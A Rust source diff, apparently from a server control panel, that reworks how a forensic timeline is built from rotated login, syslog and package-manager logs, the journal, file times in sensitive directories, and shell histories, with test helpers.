+/// The names of a log and of the parts logrotate moved aside, the newest first, and of the compressed ones:
+/// NAME, then NAME.1 and NAME.2, or with dateext, the Red Hat family's way, NAME-20261220.
+fn parts_of(root: &Root, path: &str) -> (Vec<String>, Vec<String>) {
+    let (dir, name) = path.rsplit_once('/').unwrap_or(("", path));
+    let mut v: Vec<(i64, bool, String)> = Vec::new();
+    for n in root.list(dir) {
+        let Some(rest) = n.strip_prefix(name) else { continue };
+        let (rest, packed) = match rest.rsplit_once('.') {
+            Some((r, "gz" | "xz" | "bz2" | "zst" | "lz4")) => (r, true),
+            _ => (rest, false),
+        };
+        // a higher number is older, a later date newer
+        let age = match rest.split_at_checked(1) {
+            Some((".", d)) => d.parse::<i64>().ok(),
+            Some(("-", d)) if d.len() >= 8 => d.replace('-', "").parse::<i64>().ok().map(|d| -d),
+            _ => None,
+        };
+        v.extend(age.map(|a| (a, packed, format!("{dir}/{n}"))));
+    }
+    v.sort();
+    let (packed, plain): (Vec<_>, Vec<_>) = v.into_iter().partition(|p| p.1);
+    (std::iter::once(path.to_string()).chain(plain.into_iter().map(|p| p.2)).collect(), packed.into_iter().map(|p| p.2).collect())
+}
+
+/// How a log is written: in lines, or in records of so many bytes.
+#[derive(Clone, Copy)]
+enum Written {
+    Lines,
+    Records(usize),
+}
+
+/// A log as far as it was read.
+#[derive(Default)]
+struct Log {
+    /// Each part's path and content, the oldest first.
+    parts: Vec<(String, Vec<u8>)>,
+    /// When it begins, where a line or record says so.
+    begins: Option<i64>,
+    /// What wasn't read, and why.
+    notes: Vec<(String, String)>,
+}
+
+/// The newest `most` bytes of a log and its older parts, back to the one that `from` is in. `begins` says when
+/// a part begins.
+fn read_log(root: &Root, path: &str, from: i64, most: u64, how: Written, begins: impl Fn(&[u8]) -> Option<i64>) -> Log {
+    let (names, packed) = parts_of(root, path);
+    let mut log = Log::default();
+    let mut left = most;
+    for name in names {
+        if log.begins.is_some_and(|b| b <= from) {
+            break;
+        }
+        if left == 0 {
+            log.notes.push((name, format!("not read: the newer parts have {} already", crate::util::fmt_bytes(most))));
+            break;
+        }
+        let room = left;
+        let (mut b, before) = match end_of(root, &name, room) {
+            Ok(x) => x,
+            Err(e) if e.kind() == std::io::ErrorKind::NotFound => continue,
+            Err(e) => {
+                log.notes.push((name.clone(), crate::util::unreadable(&name, &e)));
+                continue;
+            }
+        };
+        left -= (b.len() as u64).min(left);
+        // a part begins in the middle of a line or a record: what is whole comes after it
+        let torn = match how {
+            Written::Lines if before > 0 => b.iter().position(|c| *c == b'\n').map_or(b.len(), |i| i + 1),
+            Written::Lines => 0,
+            Written::Records(n) => {
+                if !(before + b.len() as u64).is_multiple_of(n as u64) {
+                    log.notes.push((name.clone(), format!("its length isn't a whole number of records of {n} bytes: it was cut off, or another kind of machine wrote it")));
+                }
+                (n - before as usize % n) % n
+            }
+        };
+        b.drain(..torn.min(b.len()));
+        let begin = begins(&b);
+        if before > 0 && begin.is_none_or(|t| t > from) {
+            log.notes.push((name.clone(), format!("only its last {} were read{}", crate::util::fmt_bytes(room), begin.map(|t| format!(", from {} on", stamp(t))).unwrap_or_default())));
+        }
+        log.begins = begin.or(log.begins);
+        log.parts.insert(0, (name, b));
+    }
+    if let Some(p) = packed.first().filter(|_| log.begins.is_none_or(|b| b > from)) {
+        log.notes.push((p.clone(), "compressed parts of a log aren't read".into()));
+    }
+    log
+}
+
 // ------------------------------------------------------------------------------- packages
+
+/// The stamp of a line of the package manager's log: "2026-12-06 10:00:01 …" (dpkg), "2026-12-06T10:00:01+0000 …"
+/// (dnf), "[…] …" (pacman).
+fn package_stamp(family: Family, l: &str) -> &str {
+    match family {
+        Family::Debian => l.get(..19).unwrap_or(""),
+        Family::Arch => l.trim_start_matches('[').split(']').next().unwrap_or(""),
+        _ => l.split(' ').next().unwrap_or(""),
+    }
+}
 
 /// The package manager's log as events, the changes of one minute and one kind as one: an update of two
 /// hundred packages is one thing that happened.
 pub fn package_events(family: Family, text: &str, file: &str, now: i64) -> Vec<Event> {
+    use crate::sys::packages::{dnf_changes, parse_dpkg_log, parse_pacman_log, Change};
+    let by_line = |parse: fn(&str) -> Vec<Change>| text.lines().flat_map(|l| parse(l).into_iter().map(move |c| (package_stamp(family, l), c))).collect::<Vec<_>>();
+    let changes = match family {
+        Family::Debian => by_line(parse_dpkg_log),
+        Family::Rhel => dnf_changes(text),
+        Family::Arch => by_line(parse_pacman_log),
+        Family::Other => return Vec::new(),
+    };
     let mut by: BTreeMap<(i64, String), Vec<String>> = BTreeMap::new();
-    for l in text.lines() {
-        // the stamp: "2026-12-06 10:00:01 …" (dpkg), "2026-12-06T10:00:01+0000 …" (dnf), "[…] …" (pacman)
-        let (t, parsed) = match family {
-            Family::Debian => (l.get(..19).unwrap_or(""), crate::sys::packages::parse_dpkg_log(l)),
-            Family::Rhel => (l.split(' ').next().unwrap_or(""), crate::sys::packages::parse_dnf_log(l)),
-            Family::Arch => (l.trim_start_matches('[').split(']').next().unwrap_or(""), crate::sys::packages::parse_pacman_log(l)),
-            Family::Other => return Vec::new(),
-        };
-        let (Some(at), Some(c)) = (moment(t, now), parsed.into_iter().next()) else { continue };
+    for (t, c) in changes {
+        let Some(at) = moment(t, now) else { continue };
         let act = match c.action.as_str() {
             "install" | "installed" => "installed",
-            "upgrade" | "upgraded" => "upgraded",
-            "remove" | "purge" | "erase" | "erased" | "removed" => "removed",
+            "upgrade" => "upgraded",
+            "downgrade" => "downgraded",
+            "reinstall" => "reinstalled",
+            "remove" | "purge" | "erase" | "obsoleted" => "removed",
             a => a,
         };
         let v = by.entry((at - at.rem_euclid(60), act.to_string())).or_default();
@@ -560,44 +902,119 @@ pub struct Stat {
 /// programs, start-up entries, settings, keys and temporary files are, which is where an intruder works
 /// too. The homes are added with their dot files.
 const PLACES: &[(&str, usize)] = &[
-    ("/etc", 8), ("/root", 3), ("/tmp", 6), ("/var/tmp", 6), ("/dev/shm", 6), ("/usr/local", 8), ("/opt", 5), ("/usr/bin", 1), ("/usr/sbin", 1), ("/bin", 1), ("/sbin", 1), ("/boot", 3), ("/var/spool/cron", 3), ("/var/spool/at", 2),
-    ("/usr/lib/systemd/system", 2), ("/usr/lib/modules-load.d", 1), ("/usr/lib/security", 1), ("/usr/lib64/security", 1), ("/usr/lib/x86_64-linux-gnu/security", 1), ("/var/www", 6), ("/srv", 5), ("/run/systemd/system", 2),
+    ("/etc", 8), ("/root", 3), ("/boot", 3), ("/var/spool/cron", 3), ("/var/spool/at", 2), ("/usr/lib/systemd/system", 2), ("/run/systemd/system", 2), ("/usr/lib/modules-load.d", 1), ("/usr/lib/security", 1), ("/usr/lib64/security", 1), ("/usr/lib/x86_64-linux-gnu/security", 1),
+    ("/usr/bin", 1), ("/usr/sbin", 1), ("/bin", 1), ("/sbin", 1), ("/usr/local", 8), ("/opt", 5), ("/tmp", 6), ("/var/tmp", 6), ("/dev/shm", 6), ("/srv", 5), ("/var/www", 6),
 ];
+/// What starts something or lets somebody in, below a home, and is read before the rest of it.
+const START_DIRS: [&str; 5] = [".ssh", ".config/systemd", ".config/autostart", ".local/bin", ".local/share/systemd"];
+/// So many entries of one place are read before it is the next one's turn.
+const TURN: usize = 1000;
+
+/// A directory still to be read: its real path (a name can hold bytes that aren't text), the one shown, and
+/// how deep to go.
+type Dir = (PathBuf, String, usize);
+
+/// One of the [`PLACES`] or a home, as far as it was read.
+struct Place {
+    name: String,
+    todo: VecDeque<Dir>,
+    /// The directory being read.
+    open: Option<(std::fs::ReadDir, String, usize)>,
+    files: Vec<Stat>,
+}
+
+impl Place {
+    fn new(root: &Root, name: &str, dirs: impl Iterator<Item = (String, usize)>) -> Place {
+        Place { name: name.into(), todo: dirs.map(|(d, n)| (root.p(&d), d, n)).collect(), open: None, files: Vec::new() }
+    }
+
+    /// There is more to read.
+    fn more(&self) -> bool {
+        self.open.is_some() || !self.todo.is_empty()
+    }
+
+    /// Read `most` entries further; how many there were, a long path counting for several.
+    fn turn(&mut self, seen: &mut HashSet<(u64, u64)>, most: usize) -> usize {
+        let mut n = 0;
+        while n < most {
+            let Some((entries, dir, depth)) = &mut self.open else {
+                let Some((real, dir, depth)) = self.todo.pop_front() else { break };
+                // /bin is a link to /usr/bin on most systems, and a directory of two places is read once
+                if let Ok(m) = std::fs::symlink_metadata(&real)
+                    && m.is_dir()
+                    && seen.insert((m.dev(), m.ino()))
+                {
+                    self.open = std::fs::read_dir(&real).ok().map(|rd| (rd, dir, depth));
+                }
+                continue;
+            };
+            let Some(e) = entries.next() else {
+                self.open = None;
+                continue;
+            };
+            let Some((e, m)) = e.ok().and_then(|e| e.metadata().ok().map(|m| (e, m))) else { continue };
+            let path = format!("{}/{}", dir.trim_end_matches('/'), e.file_name().to_string_lossy());
+            if m.is_dir() && *depth > 1 {
+                self.todo.push_back((e.path(), path.clone(), *depth - 1));
+            }
+            n += 1 + path.len() / PATH;
+            self.files.push(stat_of(path, &m));
+        }
+        n
+    }
+}
+
+/// Every file of the [`PLACES`] and of the homes, once, at most `most` of them: each place is read breadth
+/// first and gets its turn, so that one with very many files (a cache below /var/www, or a /tmp that
+/// somebody filled on purpose) runs out by itself and leaves the others whole.
+fn places(root: &Root, most: usize) -> Vec<Place> {
+    let mut v: Vec<Place> = Vec::new();
+    let homes = crate::sys::preload::homes(root);
+    // a component that is a link would show another place's files under this home's name
+    let real = |h: &str, d: &str| d.match_indices('/').map(|(i, _)| i).chain([d.len()]).all(|i| std::fs::symlink_metadata(root.p(&format!("{h}/{}", &d[..i]))).is_ok_and(|m| m.is_dir()));
+    let start = |h: &str| START_DIRS.iter().filter(|d| real(h, d)).map(|d| (format!("{h}/{d}"), 4)).collect::<Vec<_>>();
+    for (p, depth) in PLACES {
+        let own = if homes.iter().any(|h| h == p) { start(p) } else { Vec::new() };
+        v.push(Place::new(root, p, own.into_iter().chain([(p.to_string(), *depth)])));
+    }
+    for h in homes.iter().filter(|h| !PLACES.iter().any(|(p, _)| p == h)) {
+        // two levels of a home, unless it lies in one of the places, which goes deeper
+        let below = PLACES.iter().any(|(p, depth)| h.strip_prefix(p).is_some_and(|r| r.starts_with('/') && r.matches('/').count() + 2 <= *depth));
+        v.push(Place::new(root, h, start(h).into_iter().chain((!below).then(|| (h.clone(), 2)))));
+    }
+    let mut seen = HashSet::new();
+    let mut left = most;
+    while left > 0 && v.iter().any(Place::more) {
+        for p in v.iter_mut().filter(|p| p.more()) {
+            left = left.saturating_sub(p.turn(&mut seen, TURN.min(left)));
+        }
+    }
+    v
+}
+
+/// What to say of the places that weren't read to their end; None where all were.
+fn unfinished(v: &[Place]) -> Option<String> {
+    let names: Vec<String> = v.iter().filter(|p| p.more()).map(|p| sanitize(&p.name)).collect();
+    (!names.is_empty()).then(|| format!("only {} files were looked at, and these places weren't read to their end: {}", v.iter().map(|p| p.files.len()).sum::<usize>(), ellipsize(&names.join(", "), 300)))
+}
 
 /// Every file of [`PLACES`] and of the homes, once; and whether there were more than [`MAX_FILES`].
 pub fn walk(root: &Root) -> (Vec<Stat>, bool) {
-    let mut out = Vec::new();
-    let mut todo: Vec<(String, usize)> = PLACES.iter().map(|(p, d)| (p.to_string(), *d)).collect();
-    // two levels of a home, and everything below its hidden directories that start or let somebody in
-    for h in crate::sys::preload::homes(root) {
-        if !PLACES.iter().any(|(p, _)| *p == h) {
-            todo.push((h.clone(), 2));
-        }
-        todo.extend([".ssh", ".config/systemd", ".config/autostart", ".local/bin", ".local/share/systemd"].iter().map(|d| (format!("{h}/{d}"), 4)));
+    let v = places(root, MAX_FILES);
+    let cut = v.iter().any(Place::more);
+    (v.into_iter().flat_map(|p| p.files).collect(), cut)
+}
+
+/// The body file of [`walk`]'s files, and what to say where there were too many: a line that starts with #
+/// says it in the file as well, which mactime(1) skips.
+pub fn bodyfile_of(root: &Root) -> (String, Option<String>) {
+    let v = places(root, MAX_FILES);
+    let note = unfinished(&v);
+    let mut out = note.iter().map(|n| format!("# {n}\n")).collect::<String>();
+    for p in &v {
+        out.push_str(&bodyfile(&p.files));
     }
-    let mut seen = std::collections::HashSet::new();
-    let mut cut = false;
-    while let Some((dir, depth)) = todo.pop() {
-        // /bin is a link to /usr/bin on most systems, and a directory of two places is read once
-        let Ok(m) = std::fs::symlink_metadata(root.p(&dir)) else { continue };
-        if !m.is_dir() || !seen.insert((m.dev(), m.ino())) {
-            continue;
-        }
-        let Ok(rd) = std::fs::read_dir(root.p(&dir)) else { continue };
-        for e in rd.flatten() {
-            if out.len() >= MAX_FILES {
-                cut = true;
-                return (out, cut);
-            }
-            let Ok(m) = e.metadata() else { continue };
-            let path = format!("{}/{}", dir.trim_end_matches('/'), e.file_name().to_string_lossy());
-            if m.is_dir() && depth > 1 {
-                todo.push((path.clone(), depth - 1));
-            }
-            out.push(stat_of(path, &m));
-        }
-    }
-    (out, cut)
+    (out, note)
 }
 
 /// The facts of one file.
@@ -662,10 +1079,10 @@ pub fn file_events(files: &[Stat], from: i64, to: i64) -> Vec<Event> {
             add(f.btime, "created or replaced");
         }
         // a new file's content and metadata change as it is made
-        if in_window(f.mtime) && (f.mtime - f.btime).abs() > 1 {
+        if in_window(f.mtime) && f.mtime.abs_diff(f.btime) > 1 {
             add(f.mtime, "content changed");
         }
-        if in_window(f.ctime) && (f.ctime - f.btime).abs() > 1 && (f.ctime - f.mtime).abs() > 1 {
+        if in_window(f.ctime) && f.ctime.abs_diff(f.btime) > 1 && f.ctime.abs_diff(f.mtime) > 1 {
             add(f.ctime, "mode, owner, name or times changed");
         }
     }
@@ -742,112 +1159,243 @@ fn program_events(from: i64, to: i64) -> Vec<Event> {
 }
 
 /// Events that repeat (the same account doing the same, a job that runs every minute) folded into the
-/// first, with how often and until when: 1,440 lines for one cron job hide everything between them.
-pub fn fold(events: Vec<Event>) -> Vec<Event> {
-    let mut seen: HashMap<(Source, String, String), (usize, i64)> = HashMap::new();
+/// first, which gets how often and the last time.
+fn merge(events: Vec<Event>) -> Vec<Event> {
+    let mut seen: HashMap<(Source, String, String, i64), usize> = HashMap::new();
     let mut out: Vec<Event> = Vec::new();
     for e in events {
-        // logins and changes stay one by one: each has its own meaning
-        if !matches!(e.source, Source::Job | Source::Service | Source::Kernel) {
-            out.push(e);
-            continue;
-        }
-        let k = (e.source, e.who.clone(), e.what.clone());
-        match seen.get_mut(&k) {
-            Some((i, last)) => {
-                out[*i].times += 1;
-                *last = e.at;
+        // logins and changes stay one by one: each has its own meaning; refusals go by the hour
+        let hour = match e.source {
+            Source::Job | Source::Service | Source::Kernel => 0,
+            _ if refused(&e) => 1 + e.at / 3600,
+            _ => {
+                out.push(e);
+                continue;
             }
-            None => {
-                seen.insert(k, (out.len(), e.at));
+        };
+        match seen.entry((e.source, e.who.clone(), e.what.clone(), hour)) {
+            Entry::Occupied(i) => {
+                let first = &mut out[*i.get()];
+                first.times += e.times;
+                first.until = first.until.max(e.until).max(e.at).max(first.at);
+                first.at = first.at.min(e.at);
+            }
+            Entry::Vacant(v) => {
+                v.insert(out.len());
                 out.push(e);
             }
         }
     }
-    for (i, last) in seen.into_values() {
-        if out[i].times > 1 {
-            out[i].what = format!("{} ({} times, last {})", out[i].what, out[i].times, stamp(last));
-        }
+    out
+}
+
+/// Events that repeat folded into the first, with how often and until when: 1,440 lines for one cron job
+/// hide everything between them.
+pub fn fold(events: Vec<Event>) -> Vec<Event> {
+    let mut out = merge(events);
+    for e in out.iter_mut().filter(|e| e.times > 1 && e.until > 0) {
+        e.what = format!("{} ({} times, last {})", e.what, e.times, stamp(e.until));
     }
     out
+}
+
+/// What was collected so far: the time line, and the events by kind and, for files, by place, with whether
+/// some of the kind had to go already.
+#[derive(Default)]
+struct Gathered {
+    line: Timeline,
+    kinds: BTreeMap<(Source, String), (Vec<Event>, bool)>,
+}
+
+impl Gathered {
+    /// The events of one source that lie in the window, and that it was read.
+    fn take(&mut self, name: &str, events: Vec<Event>) {
+        let n = self.add("", events);
+        self.line.read.push((name.to_string(), Ok(n)));
+    }
+
+    /// Events of `place` (for files, else nothing); how many lie in the window. Of one kind no more than twice
+    /// what can be shown stays in memory.
+    fn add(&mut self, place: &str, events: Vec<Event>) -> usize {
+        let mut n = 0;
+        for e in events.into_iter().filter(|e| e.at >= self.line.from && e.at <= self.line.to) {
+            n += 1;
+            let of = if refused(&e) { REFUSED } else { place };
+            let kind = self.kinds.entry((e.source, of.to_string())).or_default();
+            kind.0.push(e);
+            if kind.0.len() >= 2 * MAX_EVENTS {
+                newest(kind, MAX_EVENTS);
+            }
+        }
+        n
+    }
+
+    /// That something wasn't read, or not all of it.
+    fn note(&mut self, name: &str, why: String) {
+        self.line.read.push((sanitize(name), Err(why)));
+    }
+
+    /// A log's parts as events, and what wasn't read of it.
+    fn log(&mut self, log: &Log, events: impl Fn(&[u8], &str) -> Vec<Event>) {
+        for (p, b) in &log.parts {
+            self.take(p, events(b, p));
+        }
+        for (p, why) in &log.notes {
+            self.note(p, why.clone());
+        }
+    }
+
+    /// All of it in order. Where there is too much, each kind keeps its newest, up to its share.
+    fn done(mut self) -> Timeline {
+        for k in self.kinds.values_mut() {
+            newest(k, usize::MAX);
+        }
+        let most = share(&self.kinds.values().map(|k| k.0.len()).collect::<Vec<_>>(), MAX_EVENTS);
+        let mut all = Vec::new();
+        for ((source, place), mut kind) in std::mem::take(&mut self.kinds) {
+            newest(&mut kind, most);
+            if kind.1 {
+                self.line.cut = true;
+                let what = if source == Source::File { format!("files in {}", sanitize(&place)) } else { format!("{}{}", if place.is_empty() { "" } else { "refused: " }, source.label()) };
+                self.note(&what, format!("only the newest {} events are shown, from {} on: choose a shorter window for the others", kind.0.len(), stamp(kind.0.first().map_or(0, |e| e.at))));
+            }
+            all.append(&mut kind.0);
+        }
+        // sshd says it in the journal and in wtmp: the journal's line has the key, wtmp's the terminal; both stay
+        all.sort_by(|a, b| a.at.cmp(&b.at).then(a.source.cmp(&b.source)));
+        self.line.events = fold(all);
+        self.line
+    }
+}
+
+/// The events of one kind folded and in order, and the oldest left out where there are more than `most`.
+fn newest((events, cut): &mut (Vec<Event>, bool), most: usize) {
+    events.sort_by_key(|e| e.at);
+    *events = merge(std::mem::take(events));
+    let over = events.len().saturating_sub(most);
+    events.drain(..over);
+    *cut |= over > 0;
+}
+
+/// What the journal and syslog's files say. Both say the same, so the files count only for the time before the
+/// journal's own messages begin: on the Red Hat family it is in memory, and each restart empties it.
+fn told(g: &mut Gathered, ctx: &Ctx, now: i64) {
+    let (from, to) = (g.line.from, g.line.to);
+    let reaches = journal_reaches(ctx, from);
+    let mut kinds = match journal(ctx, from, to) {
+        Ok(v) => v,
+        Err(e) => {
+            g.note("journal", e);
+            Vec::new()
+        }
+    };
+    let oldest = kinds.iter().filter_map(|t| t.oldest).min();
+    // for each kind, the time before which the files are asked, and the journal's events around it
+    let mut before: BTreeMap<Source, (i64, Vec<Event>)> = BTreeMap::new();
+    for t in &kinds {
+        let at = if reaches && t.part.is_none() { i64::MIN } else { t.oldest.unwrap_or(i64::MAX) };
+        before.insert(t.source, (at, t.events.iter().filter(|e| e.at <= at.saturating_add(2)).cloned().collect()));
+    }
+    if !kinds.is_empty() {
+        g.take("journal", kinds.iter_mut().flat_map(|t| std::mem::take(&mut t.events)).collect());
+    }
+    for t in &kinds {
+        if let Some(why) = &t.part {
+            g.note(&format!("journal, {}", t.label), format!("{why}{}", t.oldest.map(|o| format!(", from {} on", stamp(o))).unwrap_or_default()));
+        }
+    }
+    let missing = |s: &Source| before.get(s).is_none_or(|(at, _)| *at > from);
+    // from when on a file has what is asked of each kind; units are in none
+    let mut begins: HashMap<Source, i64> = HashMap::new();
+    for (sources, names) in FILES {
+        if !sources.iter().any(missing) {
+            continue;
+        }
+        let Some(path) = names.iter().map(|n| format!("/var/log/{n}")).find(|p| ctx.root.exists(p)) else { continue };
+        let log = read_log(&ctx.root, &path, from, MAX_LOG, Written::Lines, |b| String::from_utf8_lossy(&b[..b.len().min(1 << 16)]).lines().find_map(|l| syslog_line(l, now)).map(|l| l.0));
+        begins.extend(log.begins.iter().flat_map(|b| sources.iter().map(|s| (*s, *b))));
+        g.log(&log, |b, p| {
+            let mut v = syslog_events(&String::from_utf8_lossy(b), p, now);
+            v.retain(|e| {
+                sources.contains(&e.source)
+                    && before.get(&e.source).is_none_or(|(at, around)| {
+                        // the two can write one message in two seconds next to each other
+                        e.at < at.saturating_sub(1) || e.at <= at.saturating_add(1) && !around.iter().any(|j| j.at.abs_diff(e.at) < 2 && j.who == e.who && j.what == e.what)
+                    })
+            });
+            v
+        });
+    }
+    let short: Vec<&(Source, &str, &[&str])> = ASKED.iter().filter(|(s, ..)| !reaches && begins.get(s).is_none_or(|b| *b > from)).collect();
+    if !short.is_empty() {
+        let first = short.iter().filter_map(|(s, ..)| begins.get(s).copied()).chain(oldest).min();
+        let of = if short.len() < ASKED.len() { format!("logs of {}", short.iter().map(|(_, label, _)| *label).collect::<Vec<_>>().join(", ")) } else { "logs".into() };
+        g.note(&of, match first {
+            Some(t) => format!("neither the journal nor a log file goes back further than {}", stamp(t)),
+            None => "neither the journal nor a log file has anything from this time".into(),
+        });
+    }
 }
 
 /// The time line from `from` to `to` (seconds since 1970).
 pub fn collect(ctx: &Ctx, from: i64, to: i64) -> Timeline {
     let now = crate::util::now_epoch() as i64;
     let root = &ctx.root;
-    let mut t = Timeline { from, to, ..Default::default() };
-    let mut all: Vec<Event> = Vec::new();
-    let within = |v: Vec<Event>| v.into_iter().filter(|e| e.at >= from && e.at <= to).collect::<Vec<_>>();
-    let mut take = |t: &mut Timeline, name: &str, r: Result<Vec<Event>, String>| {
-        t.read.push((name.to_string(), r.map(|v| { let n = v.len(); all.extend(v); n })));
-    };
-    let why = |p: &str, e: &std::io::Error| crate::util::unreadable(p, e);
+    let mut g = Gathered { line: Timeline { from, to, ..Default::default() }, ..Default::default() };
 
-    // logins: the current file and the one before it
-    let mut any = false;
-    for f in ["/var/log/wtmp.1", "/var/log/wtmp"] {
-        match root.read(f) {
-            Ok(b) => { any = true; take(&mut t, f, Ok(within(wtmp_events(&b, f)))) }
-            Err(e) if e.kind() == std::io::ErrorKind::NotFound => {}
-            Err(e) => take(&mut t, f, Err(why(f, &e))),
-        }
-    }
-    if ctx.have("wtmpdb") {
+    // logins
+    let begins = |b: &[u8]| records(b, RECORD).map(|r| r.4).find(|t| *t > 0);
+    let wtmp = read_log(root, "/var/log/wtmp", from, MAX_LOG, Written::Records(RECORD.0), begins);
+    g.log(&wtmp, wtmp_events);
+    let wtmpdb = ctx.have("wtmpdb");
+    if wtmpdb {
         let o = ctx.cmd(&["wtmpdb", "last", "--time-format", "iso", "-w"]);
-        any = true;
-        take(&mut t, "wtmpdb", if o.ok() { Ok(within(wtmpdb_events(&o.out, now))) } else { Err(o.reason()) });
+        if o.ok() { g.take("wtmpdb", wtmpdb_events(&o.out, now)) } else { g.note("wtmpdb", o.reason()) }
     }
-    if !any {
-        take(&mut t, "login records", Err("neither wtmp nor wtmpdb is here: the logins come from the journal alone".into()));
+    if wtmp.parts.is_empty() && wtmp.notes.is_empty() && !wtmpdb {
+        g.note("login records", "neither wtmp nor wtmpdb is here: the logins come from the journal alone".into());
     }
     let known: Vec<String> = crate::sys::users::parse_passwd(&root.read_string("/etc/passwd").unwrap_or_default()).into_iter().map(|p| p.0).collect();
-    match root.read("/var/log/btmp") {
-        Ok(b) => take(&mut t, "/var/log/btmp", Ok(btmp_events(&b, "/var/log/btmp", from, to, &known))),
-        Err(e) if e.kind() == std::io::ErrorKind::NotFound => {}
-        Err(e) => take(&mut t, "/var/log/btmp", Err(why("/var/log/btmp", &e))),
-    }
-    // the journal, else the files syslog writes
-    let j = journal(ctx, from, to);
-    let files_too = !matches!(&j, Ok(v) if !v.is_empty());
-    take(&mut t, "journal", j.map(within));
-    if files_too {
-        for f in ["/var/log/auth.log.1", "/var/log/auth.log", "/var/log/secure", "/var/log/cron", "/var/log/kern.log"] {
-            if let Some(s) = root.read_string(f) {
-                take(&mut t, f, Ok(within(syslog_events(&s, f, now))));
-            }
-        }
-    }
-    for f in match ctx.family {
-        Family::Debian => &["/var/log/dpkg.log.1", "/var/log/dpkg.log"][..],
-        Family::Rhel => &["/var/log/dnf.rpm.log.1", "/var/log/dnf.rpm.log", "/var/log/dnf5.log"][..],
+    let btmp = read_log(root, "/var/log/btmp", from, MAX_LOG, Written::Records(RECORD.0), begins);
+    g.log(&btmp, |b, p| btmp_events(b, p, from, to, &known));
+
+    told(&mut g, ctx, now);
+
+    for path in match ctx.family {
+        Family::Debian => &["/var/log/dpkg.log"][..],
+        Family::Rhel => &["/var/log/dnf.rpm.log", "/var/log/dnf5.log"][..],
         Family::Arch => &["/var/log/pacman.log"][..],
         Family::Other => &[],
     } {
-        if let Some(s) = root.read_string(f) {
-            take(&mut t, f, Ok(within(package_events(ctx.family, &s, f, now))));
+        let mut log = read_log(root, path, from, MAX_LOG, Written::Lines, |b| String::from_utf8_lossy(&b[..b.len().min(1 << 16)]).lines().find_map(|l| moment(package_stamp(ctx.family, l), now)));
+        // as one text: a transaction can begin in one part and end in the next
+        let parts = log.parts.len();
+        if let Some((name, all)) = std::mem::take(&mut log.parts).into_iter().reduce(|(_, a), (n, b)| (n, [a, b].concat())) {
+            log.parts.push((if parts > 1 { format!("{name} and its older parts") } else { name }, all));
+        }
+        g.log(&log, |b, p| package_events(ctx.family, &String::from_utf8_lossy(b), p, now));
+    }
+
+    let files = places(root, MAX_FILES);
+    let n: usize = files.iter().map(|p| g.add(&p.name, file_events(&p.files, from, to))).sum();
+    g.line.read.push(("file times".into(), Ok(n)));
+    if let Some(why) = unfinished(&files) {
+        g.note("file times", why);
+    }
+    let (typed, notes) = super::history::collect(root);
+    g.take("shell histories with times", super::history::events(&typed, from, to));
+    for (p, _, why) in notes.iter().filter(|n| n.2.starts_with(super::history::ONLY)) {
+        g.note(p, why.clone());
+    }
+    if root.is_real() {
+        g.take("running programs", program_events(from, to));
+        let eng = crate::engine::Engine::new(root.clone(), true);
+        match eng.history_access() {
+            Ok(()) => g.take("changes made with the panel", eng.history().into_iter().filter_map(|r| Some(Event::new(moment(&r.time, now)?, Source::Panel, &r.actor, format!("{}{}", r.title, if r.rolled_back.is_some() { " (rolled back since)" } else { "" }), "change history"))).collect()),
+            Err(e) => g.note("changes made with the panel", e),
         }
     }
-    let (files, cut) = walk(root);
-    take(&mut t, "file times", Ok(file_events(&files, from, to)));
-    if cut {
-        t.read.push(("file times".into(), Err(format!("only the first {MAX_FILES} files were looked at"))));
-    }
-    take(&mut t, "shell histories with times", Ok(super::history::events(&super::history::collect(root).0, from, to)));
-    if root.is_real() {
-        take(&mut t, "running programs", Ok(program_events(from, to)));
-        let eng = crate::engine::Engine::new(root.clone(), true);
-        take(&mut t, "changes made with the panel", eng.history_access().map(|()| eng.history()).map(|v| within(v.into_iter().filter_map(|r| Some(Event::new(moment(&r.time, now)?, Source::Panel, &r.actor, format!("{}{}", r.title, if r.rolled_back.is_some() { " (rolled back since)" } else { "" }), "change history"))).collect())));
-    }
-    // sshd says it in the journal and in wtmp: the journal's line has the key, wtmp's the terminal; both stay
-    all.sort_by(|a, b| a.at.cmp(&b.at).then(a.source.cmp(&b.source)));
-    let mut all = fold(all);
-    if all.len() > MAX_EVENTS {
-        t.cut = true;
-        all.drain(..all.len() - MAX_EVENTS);
-    }
-    t.events = all;
-    t
+    g.done()
 }
 
 /// `wtmpdb last --time-format iso`: "alice pts/0 10.0.0.5 2026-12-24T10:00:00+0100 - …" as logins, and
@@ -892,12 +1440,12 @@ mod tests {
     const NOW: i64 = 1_798_000_000; // 2026-12-23T04:26:40Z
 
     fn rec(kind: i16, line: &str, user: &str, host: &str, at: u32) -> Vec<u8> {
-        let mut r = vec![0u8; REC];
+        let mut r = vec![0u8; RECORD.0];
         r[..2].copy_from_slice(&kind.to_ne_bytes());
         for (o, s) in [(8, line), (44, user), (76, host)] {
             r[o..o + s.len()].copy_from_slice(s.as_bytes());
         }
-        r[340..344].copy_from_slice(&at.to_ne_bytes());
+        r[RECORD.1..RECORD.1 + 4].copy_from_slice(&at.to_ne_bytes());
         r
     }
 
@@ -921,13 +1469,39 @@ mod tests {
         assert!(syslog_moment("Dec  3 10:00:00", NOW).is_some() && syslog_moment("Foo 3 10:00:00", NOW).is_none());
     }
 
+    /// A time line of `ctx` around [`NOW`], and what was said of each source.
+    fn line_of(root: &Root, family: Family, cmds: &[(&str, i32, &str)], from: i64) -> (Timeline, String) {
+        let t = collect(&Ctx::fake(root.clone(), family, cmds), from, NOW + 60);
+        let said = t.read.iter().map(|(n, r)| format!("{n}: {r:?}\n")).collect();
+        (t, said)
+    }
+
+    fn scratch(tag: &str) -> Root {
+        let root = Root(std::env::temp_dir().join(format!("ctrlpanel-timeline-{tag}-{}", std::process::id())));
+        let _ = std::fs::remove_dir_all(&root.0);
+        put(&root, "/etc/passwd", b"root:x:0:0:root:/root:/bin/bash\n");
+        root
+    }
+
+    fn put(root: &Root, p: &str, b: &[u8]) {
+        std::fs::create_dir_all(root.p(p).parent().unwrap()).unwrap();
+        std::fs::write(root.p(p), b).unwrap();
+    }
+
+    /// The journal's answers for one kind of [`ASKED`], the newest first as -r gives them.
+    fn told_by(source: Source, from: i64, lines: &[(i64, &str, &str)]) -> (String, String) {
+        let programs = ASKED.iter().find(|a| a.0 == source).unwrap().2;
+        let out = lines.iter().rev().map(|(at, id, m)| format!("{{\"__REALTIME_TIMESTAMP\":\"{at}000000\",\"SYSLOG_IDENTIFIER\":\"{id}\",\"MESSAGE\":{}}}\n", serde_json::to_string(m).unwrap())).collect();
+        (question(source, programs, from, NOW + 60).join(" "), out)
+    }
+
     #[test]
